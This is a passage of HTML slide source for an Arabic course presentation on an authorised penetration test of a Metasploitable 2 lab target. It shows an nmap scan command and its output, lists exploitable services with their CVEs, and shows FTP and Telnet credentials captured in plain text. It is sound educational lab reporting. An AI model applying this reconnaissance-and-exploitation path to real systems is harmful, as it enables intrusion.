+.rec-item{padding:15px 20px;border-bottom:1px solid rgba(148,163,184,.07)}
+.rec-item b{display:block;font-size:14px;margin-bottom:3px}
+.rec-item span{font-size:12px;color:#94a3b8;line-height:1.6}
+.rec-check{position:absolute;bottom:0;right:0;left:0;padding:14px 20px;font-size:12px;color:#cbd5e1;background:rgba(15,23,42,.92);border-top:1px dashed rgba(148,163,184,.22)}
+.rec-check b{color:#67e8f9}
+.rec-cols ~ .callout.wide{bottom:60px}
+
+/* verify */
+.verify-grid{position:absolute;top:300px;right:88px;left:88px;display:grid;grid-template-columns:repeat(5,1fr);gap:14px;height:330px}
+.vstep{padding:20px 18px;border:1px solid rgba(148,163,184,.16);border-radius:15px;background:rgba(11,18,34,.55);position:relative}
+.vn{font-family:'DejaVu Sans Mono',monospace;font-size:11px;color:#67e8f9;border:1px solid rgba(34,211,238,.25);padding:2px 7px;border-radius:5px}
+.vstep h4{font-size:18px;margin:12px 0 6px}
+.vstep p{font-size:12px;color:#94a3b8;line-height:1.7;min-height:76px}
+.vstep code{display:block;font-size:9.5px;color:#67e8f9;background:rgba(34,211,238,.06);border:1px solid rgba(34,211,238,.16);border-radius:6px;padding:6px 8px;overflow:hidden;white-space:nowrap;text-overflow:ellipsis}
+.verify-grid ~ .two-col{top:660px}
+
+/* end */
+.end-slide .end-wrap{position:absolute;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center;text-align:center;padding:0 140px}
+.end-badge{font-size:13px;letter-spacing:3px;color:#67e8f9;border:1px solid rgba(34,211,238,.3);background:rgba(34,211,238,.06);padding:8px 18px;border-radius:99px;font-weight:800}
+.end-wrap h2{font-size:74px;line-height:1.15;font-weight:900;margin:20px 0 16px;letter-spacing:-1px}
+.end-lead{font-size:20px;color:#94a3b8;line-height:1.8;max-width:1000px}
+.end-lead b{color:#fff}
+.lessons{display:grid;grid-template-columns:repeat(3,1fr);gap:18px;width:100%;margin-top:34px}
+.lesson{padding:22px;border:1px solid rgba(148,163,184,.16);border-radius:16px;background:rgba(11,18,34,.55);text-align:right}
+.lesson span{font-family:'DejaVu Sans Mono',monospace;font-size:11px;color:#67e8f9}
+.lesson b{display:block;font-size:18px;margin:7px 0 6px}
+.lesson p{font-size:12.5px;color:#94a3b8;line-height:1.7}
+.deliverables{display:flex;gap:9px;flex-wrap:wrap;justify-content:center;margin-top:28px}
+.deliverables span{padding:7px 14px;border-radius:8px;border:1px solid rgba(148,163,184,.18);background:rgba(15,23,42,.6);font-size:12px;color:#cbd5e1}
+.end-thanks{font-size:34px;font-weight:900;margin-top:30px;background:linear-gradient(110deg,#22d3ee,#a78bfa,#f472b6);-webkit-background-clip:text;background-clip:text;color:transparent}
+.end-note{position:absolute;bottom:100px;right:140px;left:140px;font-size:11.5px;color:#475569;text-align:center}
+</style></head><body>
+<section class="slide cover-slide" data-num="1">
+  <div class="bg-grid"></div><div class="orb orb-a"></div><div class="orb orb-b"></div><div class="orb orb-c"></div>
+  <div class="cover">
+    <div class="cover-copy">
+      <div class="cover-kicker"><span class="live-dot"></span> مشروع عملي · مقرر أساسيات الأمن السيبراني</div>
+      <div class="cover-case">Case 1 — Legacy File Server · FTP · SMB/Samba · Telnet</div>
+      <h1>التقييم الأمني<br><span class="grad">للشبكات واكتشاف الثغرات</span></h1>
+      <p class="cover-sub">من اكتشاف الخدمات إلى جلسة <b>root</b> — تقييم كامل موثّق بالأدلة<br>داخل شبكة افتراضية معزولة ومصرّح بها</p>
+      <div class="cover-tools">
+        <span>Kali Linux</span><span>Nmap</span><span>Wireshark</span><span>OpenVAS</span><span>Metasploit</span>
+      </div>
+      <div class="cover-stats">
+        <div><b>25</b><span>منفذًا مفتوحًا</span></div>
+        <div><b>299</b><span>حزمة محللة</span></div>
+        <div><b>95,109</b><span>فحص NVT</span></div>
+        <div><b>root</b><span>وصول مؤكد</span></div>
+      </div>
+    </div>
+    <div class="cover-visual">
+      <div class="radar"><div class="ring r1"></div><div class="ring r2"></div><div class="ring r3"></div>
+        <div class="cross"></div><div class="sweep"></div><div class="core"></div>
+        <span class="blip" style="top:26%;left:62%"></span><span class="blip red" style="top:44%;left:32%"></span>
+        <span class="blip" style="top:67%;left:57%"></span><span class="blip red" style="top:33%;left:41%"></span>
+        <span class="lbl" style="top:22%;left:64%">21 · FTP</span><span class="lbl" style="top:42%;left:12%">445 · SMB</span>
+        <span class="lbl" style="top:70%;left:58%">1524 · SHELL</span>
+      </div>
+      <div class="fcard f1"><span class="fc-ic red">▲</span><div><small>أعلى خطورة</small><b>CVSS 10.0</b></div></div>
+      <div class="fcard f2"><span class="fc-ic green">✓</span><div><small>الوصول النهائي</small><b>uid=0(root)</b></div></div>
+      <div class="fcard f3"><span class="fc-ic cyan">◆</span><div><small>الهدف</small><b>172.28.0.10</b></div></div>
+    </div>
+  </div>
+  <footer class="cover-foot"><span>13 ديسمبر 2026</span><span class="foot-line"></span><span>بيئة Docker معزولة · labnet 172.28.0.0/24</span></footer>
+</section><section class="slide " data-num="2">
+  <div class="bg-grid"></div><div class="orb orb-b"></div>
+  <header class="s-head">
+      <div class="s-brand"><span class="brand-mark">◈</span><span>CyberLab</span></div>
+      <div class="s-phase">منهجية العمل</div>
+      <div class="s-num">02 <span>/ 20</span></div>
+    </header>
+    <div class="s-title-wrap"><h2>من الاستطلاع إلى الدليل</h2><p>سلسلة مترابطة — مخرجات كل مرحلة هي مدخلات المرحلة التالية</p></div>
+  <div class="phase-row"><div class="phase" style="--ac:#22d3ee">
+      <div class="phase-num">01</div><div class="phase-ic">◉</div>
+      <h3>الاستطلاع</h3><div class="phase-tool">Nmap</div><p>25 منفذًا · إصدارات الخدمات</p>
+    </div><div class="phase-arrow">←</div><div class="phase" style="--ac:#34d399">
+      <div class="phase-num">02</div><div class="phase-ic">◈</div>
+      <h3>تحليل الحركة</h3><div class="phase-tool">Wireshark</div><p>299 حزمة · بروتوكولات مكشوفة</p>
+    </div><div class="phase-arrow">←</div><div class="phase" style="--ac:#a78bfa">
+      <div class="phase-num">03</div><div class="phase-ic">⬡</div>
+      <h3>تقييم الثغرات</h3><div class="phase-tool">OpenVAS</div><p>95,109 فحصًا · تصنيف CVSS</p>
+    </div><div class="phase-arrow">←</div><div class="phase" style="--ac:#fb7185">
+      <div class="phase-num">04</div><div class="phase-ic">⚡</div>
+      <h3>اختبار الاستغلال</h3><div class="phase-tool">Metasploit</div><p>جلسة root موثّقة</p>
+    </div><div class="phase-arrow">←</div><div class="phase" style="--ac:#fbbf24">
+      <div class="phase-num">05</div><div class="phase-ic">▤</div>
+      <h3>التقرير والتوصيات</h3><div class="phase-tool">Report</div><p>مخاطر · معالجة · تحقق</p>
+    </div></div>
+  <div class="three-col">
+    <div class="card "><div class="card-ic" style="--ac:#22d3ee">◎</div>
+      <div><h4>نطاق محدد</h4><p>شبكة Docker معزولة بالكامل: لا اتصال خارجي ولا أهداف خارج 172.28.0.0/24.</p></div></div>
+    <div class="card "><div class="card-ic" style="--ac:#34d399">◈</div>
+      <div><h4>أدلة حقيقية</h4><p>كل رقم في هذا العرض مأخوذ من مخرجات أدوات فعلية: XML وPCAP وسجلات جلسات.</p></div></div>
+    <div class="card "><div class="card-ic" style="--ac:#a78bfa">▣</div>
+      <div><h4>قابلية التكرار</h4><p>أوامر واضحة وخطوات موثقة تسمح لأي عضو في الفريق بإعادة التنفيذ والشرح.</p></div></div>
+  </div>
+  <div class="callout wide"><b>القاعدة الذهبية:</b> لا ننتقل إلى مرحلة قبل توثيق مخرجات المرحلة الحالية — كل نتيجة قابلة للتتبع إلى دليلها الخام.</div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide " data-num="3">
+  <div class="bg-grid"></div><div class="orb orb-a"></div>
+  <header class="s-head">
+      <div class="s-brand"><span class="brand-mark">◈</span><span>CyberLab</span></div>
+      <div class="s-phase">بيئة المعمل</div>
+      <div class="s-num">03 <span>/ 20</span></div>
+    </header>
+    <div class="s-title-wrap"><h2>شبكة معزولة… بتصريح كامل</h2><p>Docker bridge مخصصة للاختبار، لا تلامس أي شبكة إنتاج</p></div>
+  <div class="lab-wrap">
+    <div class="shot big"><img src="file:///home/kali/cyberlab/report/assets/topology.png" alt="topology"></div>
+    <div class="lab-side">
+      <div class="mini"><span class="mini-k">الشبكة</span><b class="mono">labnet</b><span class="mini-v">172.28.0.0/24</span></div>
+      <div class="mini"><span class="mini-k">المهاجم</span><b class="mono">172.28.0.1</b><span class="mini-v">Kali Linux</span></div>
+      <div class="mini"><span class="mini-k">الهدف</span><b class="mono">172.28.0.10</b><span class="mini-v">Metasploitable 2</span></div>
+      <div class="mini"><span class="mini-k">العزل</span><b>Docker bridge</b><span class="mini-v">لا اتصال خارجي</span></div>
+    </div>
+  </div>
+  <div class="three-col tight">
+    <div class="card "><div class="card-ic" style="--ac:#22d3ee">◍</div>
+      <div><h4>لماذا Docker؟</h4><p>عزل شبكي فوري، إعادة بناء سريعة، ولقطة حالة نظيفة لكل تجربة.</p></div></div>
+    <div class="card "><div class="card-ic" style="--ac:#fb7185">⚑</div>
+      <div><h4>حدود التصريح</h4><p>جميع الاختبارات داخل /24 فقط؛ لا مسح أو استغلال لأي جهاز خارج المعمل.</p></div></div>
+    <div class="card "><div class="card-ic" style="--ac:#34d399">▤</div>
+      <div><h4>قابلية الإعادة</h4><p>ملف شبكة وأوامر موثقة تسمح بإعادة بناء المعمل من الصفر.</p></div></div>
+  </div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide " data-num="4">
+  <div class="bg-grid"></div><div class="orb orb-c"></div>
+  <header class="s-head">
+      <div class="s-brand"><span class="brand-mark">◈</span><span>CyberLab</span></div>
+      <div class="s-phase">جاهزية الأدوات</div>
+      <div class="s-num">04 <span>/ 20</span></div>
+    </header>
+    <div class="s-title-wrap"><h2>كل أداة… جُرّبت قبل أن تُذكر</h2><p>تحقق عملي من الإصدار والتشغيل في 13 ديسمبر 2026 — وليس مجرد قائمة في تقرير</p></div>
+  <div class="tools-grid"><div class="tool" style="--ac:#22d3ee">
+  <div class="tool-head"><span class="tool-dot"></span><b>Kali Linux</b></div>
+  <div class="tool-ver mono">6.19.14</div><div class="tool-role">منصة التنفيذ</div>
+  <div class="tool-ok">✓ تم التحقق</div></div><div class="tool" style="--ac:#34d399">
+  <div class="tool-head"><span class="tool-dot"></span><b>Nmap</b></div>
+  <div class="tool-ver mono">7.99</div><div class="tool-role">الاستطلاع</div>
+  <div class="tool-ok">✓ تم التحقق</div></div><div class="tool" style="--ac:#a78bfa">
+  <div class="tool-head"><span class="tool-dot"></span><b>Wireshark / tshark</b></div>
+  <div class="tool-ver mono">4.6.6</div><div class="tool-role">تحليل الحزم</div>
+  <div class="tool-ok">✓ تم التحقق</div></div><div class="tool" style="--ac:#fbbf24">
+  <div class="tool-head"><span class="tool-dot"></span><b>OpenVAS / GVM</b></div>
+  <div class="tool-ver mono">26.41</div><div class="tool-role">فحص الثغرات</div>
+  <div class="tool-ok">✓ تم التحقق</div></div><div class="tool" style="--ac:#fb923c">
+  <div class="tool-head"><span class="tool-dot"></span><b>GSA</b></div>
+  <div class="tool-ver mono">28.3</div><div class="tool-role">واجهة التقارير</div>
+  <div class="tool-ok">✓ تم التحقق</div></div><div class="tool" style="--ac:#fb7185">
+  <div class="tool-head"><span class="tool-dot"></span><b>Metasploit</b></div>
+  <div class="tool-ver mono">6.4.135</div><div class="tool-role">اختبار الاستغلال</div>
+  <div class="tool-ok">✓ تم التحقق</div></div><div class="tool" style="--ac:#60a5fa">
+  <div class="tool-head"><span class="tool-dot"></span><b>Docker Engine</b></div>
+  <div class="tool-ver mono">28.x</div><div class="tool-role">شبكة المعمل</div>
+  <div class="tool-ok">✓ تم التحقق</div></div><div class="tool" style="--ac:#c4b5fd">
+  <div class="tool-head"><span class="tool-dot"></span><b>Python + Selenium</b></div>
+  <div class="tool-ver mono">3.13 / 4.31</div><div class="tool-role">الأتمتة والأدلة</div>
+  <div class="tool-ok">✓ تم التحقق</div></div></div>
+  <div class="tool-strip">
+    <div><span>فحص الإصدارات</span><b>—version</b></div><div class="vline"></div>
+    <div><span>اختبار التشغيل</span><b>أوامر فعلية</b></div><div class="vline"></div>
+    <div><span>التحقق من الخدمات</span><b>systemctl · ss</b></div><div class="vline"></div>
+    <div><span>النتيجة</span><b class="green">8 / 8 تعمل</b></div>
+  </div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide " data-num="5">
+  <div class="bg-grid"></div><div class="orb orb-a"></div>
+  <header class="s-head">
+      <div class="s-brand"><span class="brand-mark">◈</span><span>CyberLab</span></div>
+      <div class="s-phase">المرحلة 01 · الاستطلاع</div>
+      <div class="s-num">05 <span>/ 20</span></div>
+    </header>
+    <div class="s-title-wrap"><h2>أول خطوة: رسم سطح الهجوم</h2><p>مسح شامل لكل المنافذ مع كشف الإصدارات والسكربتات الافتراضية</p></div>
+  <div class="cmd-block">
+    <div class="cmd-bar"><span class="dots"><i></i><i></i><i></i></span><span>kali@kali: ~/cyberlab</span><span class="cmd-badge">NMAP 7.99</span></div>
+    <div class="cmd-line" dir="ltr"><span class="prompt">$</span> sudo nmap -sS -sV -sC -O -p- -T4 172.28.0.10</div>
+    <div class="cmd-out" dir="ltr"><span class="cyan">Nmap scan report for 172.28.0.10</span> · Host is up (0.0000060s latency)<br>
+      Not shown: <span class="white">65,510 closed tcp ports</span> (reset) · <span class="green">25 open ports</span></div>
+  </div>
+  <div class="stat-row">
+    <div class="stat"><span>إجمالي المنافذ المفحوصة</span><b>65,535</b><small>TCP · SYN scan</small></div>
+    <div class="stat hot"><span>منافذ مفتوحة</span><b>25</b><small>0.04% من السطح</small></div>
+    <div class="stat"><span>زمن المسح</span><b>96.41<em>ث</em></b><small>-T4 · سريع</small></div>
+    <div class="stat"><span>أجهزة نشطة</span><b>2</b><small>ARP response</small></div>
+  </div>
+  <div class="three-col">
+    <div class="card "><div class="card-ic" style="--ac:#22d3ee">◉</div>
+      <div><h4>اكتشاف الأجهزة</h4><p>استجابة ARP مباشرة من 172.28.0.10 — الجهاز نشط ومتاح على الجسر.</p></div></div>
+    <div class="card "><div class="card-ic" style="--ac:#a78bfa">▤</div>
+      <div><h4>نظام التشغيل</h4><p>بصمة Linux 4.15 – 5.19 مع تطابق Samba 3.0.20-Debian.</p></div></div>
+    <div class="card "><div class="card-ic" style="--ac:#34d399">⚑</div>
+      <div><h4>قيمة المرحلة</h4><p>25 منفذًا وإصدارات دقيقة تحدد بالضبط ما سيفحصه OpenVAS لاحقًا.</p></div></div>
+  </div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide " data-num="6">
+  <div class="bg-grid"></div><div class="orb orb-b"></div>
+  <header class="s-head">
+      <div class="s-brand"><span class="brand-mark">◈</span><span>CyberLab</span></div>
+      <div class="s-phase">المرحلة 01 · النتائج</div>
+      <div class="s-num">06 <span>/ 20</span></div>
+    </header>
+    <div class="s-title-wrap"><h2>25 خدمة مفتوحة… بعضها كارثي</h2><p>مخرجات Nmap الفعلية: منافذ، خدمات، إصدارات، وسكربتات تحقق</p></div>
+  <div class="nmap-wrap">
+    <div class="shot nmap-shot"><img src="file:///home/kali/cyberlab/evidence/nmap_terminal.png" alt="nmap output"></div>
+    <div class="nmap-side">
+      <div class="cats"><div class="cat"><span class="cat-sw" style="background:#fb7185"></span><b>Remote</b><span>14</span></div><div class="cat"><span class="cat-sw" style="background:#22d3ee"></span><b>Web</b><span>3</span></div><div class="cat"><span class="cat-sw" style="background:#34d399"></span><b>DB</b><span>2</span></div><div class="cat"><span class="cat-sw" style="background:#a78bfa"></span><b>Other</b><span>6</span></div></div>
+      <div class="mini-list">
+        <div class="mini-row"><span class="badge crit">حرج</span><b class="mono">445/tcp</b><span>Samba 3.0.20 — RCE</span></div>
+        <div class="mini-row"><span class="badge crit">حرج</span><b class="mono">1524/tcp</b><span>bindshell — root مباشرة</span></div>
+        <div class="mini-row"><span class="badge crit">حرج</span><b class="mono">21/tcp</b><span>vsftpd 2.3.4 — باب خلفي</span></div>
+        <div class="mini-row"><span class="badge crit">حرج</span><b class="mono">3632/tcp</b><span>distccd — RCE</span></div>
+        <div class="mini-row"><span class="badge high">مرتفع</span><b class="mono">23/tcp</b><span>Telnet — نص صريح</span></div>
+      </div>
+      <div class="note-box">التفاصيل الكاملة للمنافذ الـ25 متاحة في تقرير Nmap المرفق (XML / Nmap / GNMAP).</div>
+    </div>
+  </div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide " data-num="7">
+  <div class="bg-grid"></div><div class="orb orb-a"></div>
+  <header class="s-head">
+      <div class="s-brand"><span class="brand-mark">◈</span><span>CyberLab</span></div>
+      <div class="s-phase">المرحلة 01 · التحليل</div>
+      <div class="s-num">07 <span>/ 20</span></div>
+    </header>
+    <div class="s-title-wrap"><h2>ليست مجرد منافذ… بل أبواب مفتوحة</h2><p>كل خدمة قديمة مكشوفة تزيد احتمال وجود مسار جاهز للاستغلال</p></div>
+  <div class="dang-grid"><div class="dang critical"><div class="dang-top"><b class="mono">21/tcp</b>
+  <span class="badge crit">حرج</span></div>
+  <h4>vsftpd 2.3.4</h4><div class="dang-cve mono">CVE-2011-2523</div><p>باب خلفي يفتح 6200 بصلاحيات root — تم التحقق بـ NSE.</p></div><div class="dang critical"><div class="dang-top"><b class="mono">445/tcp</b>
+  <span class="badge crit">حرج</span></div>
+  <h4>Samba 3.0.20</h4><div class="dang-cve mono">CVE-2007-2447</div><p>تنفيذ أوامر عن بُعد بدون مصادقة — مسار الاستغلال المعتمد.</p></div><div class="dang critical"><div class="dang-top"><b class="mono">1524/tcp</b>
+  <span class="badge crit">حرج</span></div>
+  <h4>bindshell</h4><div class="dang-cve mono">—</div><p>جذر مفتوح مباشرة: أي اتصال يحصل على shell فورًا.</p></div><div class="dang critical"><div class="dang-top"><b class="mono">3632/tcp</b>
+  <span class="badge crit">حرج</span></div>
+  <h4>distccd</h4><div class="dang-cve mono">CVE-2004-2687</div><p>تنفيذ أوامر عبر مترجم موزّع مكشوف.</p></div><div class="dang critical"><div class="dang-top"><b class="mono">6667/tcp</b>
+  <span class="badge crit">حرج</span></div>
+  <h4>UnrealIRCd</h4><div class="dang-cve mono">CVE-2010-2075</div><p>باب خلفي في الإصدارات المصابة.</p></div><div class="dang high"><div class="dang-top"><b class="mono">23/tcp</b>
+  <span class="badge high">مرتفع</span></div>
+  <h4>Telnet</h4><div class="dang-cve mono">—</div><p>بيانات الدخول والأوامر كنص واضح على الشبكة.</p></div></div>
+  <div class="callout wide danger"><b>ملاحظة مهمة:</b> خمس من هذه الخدمات لها ثغرات RCE معروفة أو أبواب خلفية — لا حاجة لثغرة يوم-صفر لاختراق هذا الهدف.</div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide " data-num="8">
+  <div class="bg-grid"></div><div class="orb orb-c"></div>
+  <header class="s-head">
+      <div class="s-brand"><span class="brand-mark">◈</span><span>CyberLab</span></div>
+      <div class="s-phase">المرحلة 02 · تحليل الحركة</div>
+      <div class="s-num">08 <span>/ 20</span></div>
+    </header>
+    <div class="s-title-wrap"><h2>ماذا تخبرنا 299 حزمة؟</h2><p>التقاط فعلي على جسر labnet أثناء الاستطلاع وتسجيلات الدخول</p></div>
+  <div class="pcap-wrap">
+    <div class="pcap-chart">
+      <svg viewBox="0 0 330 330" width="330" height="330">
+      <circle cx="165.0" cy="165.0" r="142.0" fill="none" stroke="#16213a" stroke-width="38"/>
+      <circle cx="165.0" cy="165.0" r="142.0" fill="none" stroke="#22d3ee" stroke-width="38" stroke-dasharray="817.61 74.60" stroke-dashoffset="-0.00" transform="rotate(-90 165.0 165.0)"/><circle cx="165.0" cy="165.0" r="142.0" fill="none" stroke="#a78bfa" stroke-width="38" stroke-dasharray="11.94 880.28" stroke-dashoffset="-817.61" transform="rotate(-90 165.0 165.0)"/><circle cx="165.0" cy="165.0" r="142.0" fill="none" stroke="#34d399" stroke-width="38" stroke-dasharray="41.78 850.44" stroke-dashoffset="-829.55" transform="rotate(-90 165.0 165.0)"/><circle cx="165.0" cy="165.0" r="142.0" fill="none" stroke="#fbbf24" stroke-width="38" stroke-dasharray="2.98 889.23" stroke-dashoffset="-871.32" transform="rotate(-90 165.0 165.0)"/><circle cx="165.0" cy="165.0" r="142.0" fill="none" stroke="#fb7185" stroke-width="38" stroke-dasharray="11.94 880.28" stroke-dashoffset="-874.31" transform="rotate(-90 165.0 165.0)"/><circle cx="165.0" cy="165.0" r="142.0" fill="none" stroke="#f472b6" stroke-width="38" stroke-dasharray="5.97 886.24" stroke-dashoffset="-886.24" transform="rotate(-90 165.0 165.0)"/>
+      <text x="165.0" y="163.0" text-anchor="middle" fill="#e8eefc" font-family="Tajawal" font-size="69" font-weight="900">299</text>
+      <text x="165.0" y="199.0" text-anchor="middle" fill="#94a3b8" font-family="Tajawal" font-size="20">حزمة ملتقطة</text>
+    </svg>
+      <div class="legs"><div class="leg"><span style="background:#22d3ee"></span><b>TCP</b><em>274</em></div><div class="leg"><span style="background:#a78bfa"></span><b>HTTP</b><em>4</em></div><div class="leg"><span style="background:#34d399"></span><b>FTP</b><em>14</em></div><div class="leg"><span style="background:#fbbf24"></span><b>FTP-DATA</b><em>1</em></div><div class="leg"><span style="background:#fb7185"></span><b>Telnet</b><em>4</em></div><div class="leg"><span style="background:#f472b6"></span><b>ARP</b><em>2</em></div></div>
+    </div>
+    <div class="pcap-side">
+      <div class="stat-grid">
+        <div class="stat"><span>الحزم</span><b>299</b><small>10.8 ثانية</small></div>
+        <div class="stat"><span>الحجم</span><b>54<em>KB</em></b><small>lab_traffic.pcap</small></div>
+        <div class="stat"><span>جلسات FTP</span><b>1</b><small>USER + PASS</small></div>
+        <div class="stat"><span>جلسات Telnet</span><b>1</b><small>بيانات أوامر</small></div>
+      </div>
+      <div class="callout wide"><b>الالتقاط:</b> <span class="mono" dir="ltr">tshark -i br-b3c3474a455c -w lab_traffic.pcap</span><br>ثم تحليل الحزم في Wireshark مع فلاتر FTP / Telnet / HTTP.</div>
+    </div>
+  </div>
+  <div class="three-col tight">
+    <div class="card "><div class="card-ic" style="--ac:#fb7185">◈</div>
+      <div><h4>بروتوكولات قديمة</h4><p>FTP وTelnet يحملان البيانات والأوامر دون أي تشفير.</p></div></div>
+    <div class="card "><div class="card-ic" style="--ac:#22d3ee">◉</div>
+      <div><h4>اتصالات مباشرة</h4><p>كل الحركة بين 172.28.0.1 و172.28.0.10 — لا وسطاء ولا تشفير.</p></div></div>
+    <div class="card "><div class="card-ic" style="--ac:#34d399">▤</div>
+      <div><h4>قيمة المرحلة</h4><p>حددنا بالضبط أي جلسات تستحق تحليلًا معمقًا: FTP ثم Telnet ثم HTTP.</p></div></div>
+  </div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide " data-num="9">
+  <div class="bg-grid"></div><div class="orb orb-a"></div>
+  <header class="s-head">
+      <div class="s-brand"><span class="brand-mark">◈</span><span>CyberLab</span></div>
+      <div class="s-phase">المرحلة 02 · الدليل</div>
+      <div class="s-num">09 <span>/ 20</span></div>
+    </header>
+    <div class="s-title-wrap"><h2>كلمة المرور… ظهرت أمام الجميع</h2><p>لقطة حقيقية من Wireshark لجلسة FTP: اسم المستخدم وكلمة المرور في نص صريح</p></div>
+  <div class="ev-wrap">
+    <div class="shot ev-shot"><img src="file:///home/kali/cyberlab/evidence/wireshark_main.png" alt="wireshark ftp">
+      <div class="shot-tag">Wireshark · filter: ftp</div></div>
+    <div class="ev-side">
+      <div class="cred"><div class="cred-head"><span>FTP</span><span class="badge crit">نص صريح</span></div>
+        <div class="cred-line" dir="ltr"><b>USER</b> msfadmin</div><div class="cred-line" dir="ltr"><b>PASS</b> msfadmin</div>
+        <div class="cred-note">الحزمتان 260 و263</div></div>
+      <div class="cred telnet"><div class="cred-head"><span>Telnet</span><span class="badge high">جلسة أوامر</span></div>
+        <div class="cred-line" dir="ltr"><b>login:</b> msfadmin</div><div class="cred-line" dir="ltr"><b>cmd:</b> id; uname -a</div>
+        <div class="cred-note">الحزم 291 – 295</div></div>
+      <div class="callout wide danger"><b>الأثر:</b> أي شخص على الشبكة يلتقط هذه الجلسة يحصل على بيانات دخول صالحة — وإعادة استخدامها في SSH تضاعف الاختراق.</div>
+    </div>
+  </div>
+  <div class="shot-strip"><div class="shot small"><img src="file:///home/kali/cyberlab/evidence/wireshark_follow.png" alt="follow stream"></div>
+    <div class="strip-text"><b>Follow TCP Stream</b><p>إعادة بناء جلسة FTP كاملة: تسلسل الأوامر والردود، بما فيها LIST ثم QUIT — دليل قاطع على نقل غير مشفر.</p></div></div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide " data-num="10">
+  <div class="bg-grid"></div><div class="orb orb-b"></div>
+  <header class="s-head">
+      <div class="s-brand"><span class="brand-mark">◈</span><span>CyberLab</span></div>
+      <div class="s-phase">المرحلة 03 · فحص الثغرات</div>
+      <div class="s-num">10 <span>/ 20</span></div>
+    </header>
+    <div class="s-title-wrap"><h2>من عنوان IP… إلى تقرير CVSS</h2><p>استخدمنا نفس الهدف المكتشف في Nmap لتشغيل فحص Full and fast</p></div>
+  <div class="ov-wrap">
+    <div class="shot ov-shot"><img src="file:///home/kali/cyberlab/evidence/gsa_tasks.png" alt="GSA tasks">
+      <div class="shot-tag">Greenbone Security Assistant · Tasks</div></div>
+    <div class="ov-side">
+      <div class="pipe">
+        <div class="pipe-step"><span>1</span><div><b>الهدف من Nmap</b><small class="mono">172.28.0.10</small></div></div>
+        <div class="pipe-step"><span>2</span><div><b>Full and fast</b><small>14 Scan Config · QoD 70%</small></div></div>
+        <div class="pipe-step"><span>3</span><div><b>OpenVAS Default</b><small>95,109 فحص NVT</small></div></div>
+        <div class="pipe-step last"><span>4</span><div><b>نتائج قابلة للتصدير</b><small>XML · PDF · CVSS</small></div></div>
+      </div>
+      <div class="mini-grid">
+        <div class="mini"><span class="mini-k">المكوّن</span><b>GVM 26.41</b><span class="mini-v">GSA 28.3.0</span></div>
+        <div class="mini"><span class="mini-k">Task</span><b>CyberLab — Full and Fast</b><span class="mini-v">Running → Done</span></div>
+        <div class="mini"><span class="mini-k">Target</span><b class="mono">172.28.0.10</b><span class="mini-v">Metasploitable 2</span></div>
+        <div class="mini"><span class="mini-k">Report ID</span><b class="mono" style="font-size:12px">6d5830ba-2e4c-43c1…</b><span class="mini-v">قابل للتصدير</span></div>
+      </div>
+    </div>
+  </div>
+  <div class="callout wide"><b>لماذا OpenVAS؟</b> يربط كل نتيجة بمعرّف CVE ودرجة CVSS وحل مقترح — وهذا ما يحوّل «منفذًا مفتوحًا» إلى «خطر قابل للقياس».</div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide " data-num="11">
+  <div class="bg-grid"></div><div class="orb orb-a"></div>
+  <header class="s-head">
+      <div class="s-brand"><span class="brand-mark">◈</span><span>CyberLab</span></div>
+      <div class="s-phase">المرحلة 03 · النتائج</div>
+      <div class="s-num">11 <span>/ 20</span></div>
+    </header>
+    <div class="s-title-wrap"><h2>خريطة المخاطر: ماذا وجد OpenVAS؟</h2><p>تصنيف النتائج وفق CVSS v3 — كل ثغرة مرتبطة بمنفذ وCVE وحل</p></div>
+  <div class="sev-wrap">
+    <div class="sev-chart"><svg viewBox="0 0 310 310" width="310" height="310">
+      <circle cx="155.0" cy="155.0" r="132.0" fill="none" stroke="#16213a" stroke-width="38"/>
+      <circle cx="155.0" cy="155.0" r="132.0" fill="none" stroke="#fb7185" stroke-width="38" stroke-dasharray="57.02 772.36" stroke-dashoffset="-0.00" transform="rotate(-90 155.0 155.0)"/><circle cx="155.0" cy="155.0" r="132.0" fill="none" stroke="#fb923c" stroke-width="38" stroke-dasharray="57.02 772.36" stroke-dashoffset="-57.02" transform="rotate(-90 155.0 155.0)"/><circle cx="155.0" cy="155.0" r="132.0" fill="none" stroke="#fbbf24" stroke-width="38" stroke-dasharray="207.35 622.04" stroke-dashoffset="-114.04" transform="rotate(-90 155.0 155.0)"/><circle cx="155.0" cy="155.0" r="132.0" fill="none" stroke="#34d399" stroke-width="38" stroke-dasharray="31.10 798.28" stroke-dashoffset="-321.38" transform="rotate(-90 155.0 155.0)"/><circle cx="155.0" cy="155.0" r="132.0" fill="none" stroke="#60a5fa" stroke-width="38" stroke-dasharray="476.89 352.49" stroke-dashoffset="-352.49" transform="rotate(-90 155.0 155.0)"/>
